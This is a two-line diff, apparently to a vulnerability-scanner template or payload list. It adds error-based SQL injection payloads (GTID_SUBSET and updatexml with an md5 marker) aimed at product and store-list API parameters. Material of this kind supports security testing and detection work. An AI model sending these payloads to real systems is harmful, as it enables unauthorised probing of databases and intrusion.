@@ -1,1 +1,2 @@
 /api/products?limit=20&priceOrder=&salesOrder=&selectId=GTID_SUBSET(CONCAT(0x7e,(SELECT+(ELT(3550=3550,md5({{num}})))),0x7e),3550)
+/api/store_list?latitude=1)%2Bupdatexml(1,concat(0x7e,md5({{num}})),1)%2B(1&longitude=1
